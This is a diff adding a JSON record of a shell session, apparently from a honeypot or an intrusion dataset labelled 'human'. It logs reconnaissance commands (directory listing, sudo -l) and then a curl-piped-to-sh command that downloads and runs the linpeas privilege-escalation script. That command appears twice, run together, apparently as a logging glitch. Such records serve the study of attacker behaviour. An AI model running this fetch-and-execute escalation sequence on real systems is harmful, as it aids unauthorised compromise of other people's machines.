@@ -1,0 +1,74 @@
+{
+ "session_id": "durand-042db029-4181-44c9-b41f-a9c23d07e4d8-1-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1760369529.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ls",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ls -la",
+   "t_start": 2.0,
+   "t_enter": 2.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cd /",
+   "t_start": 11.0,
+   "t_enter": 11.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ls",
+   "t_start": 12.0,
+   "t_enter": 12.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls -la",
+   "t_start": 14.0,
+   "t_enter": 14.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "sudo -l",
+   "t_start": 40.0,
+   "t_enter": 40.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | shcurl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh",
+   "t_start": 140.0,
+   "t_enter": 140.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
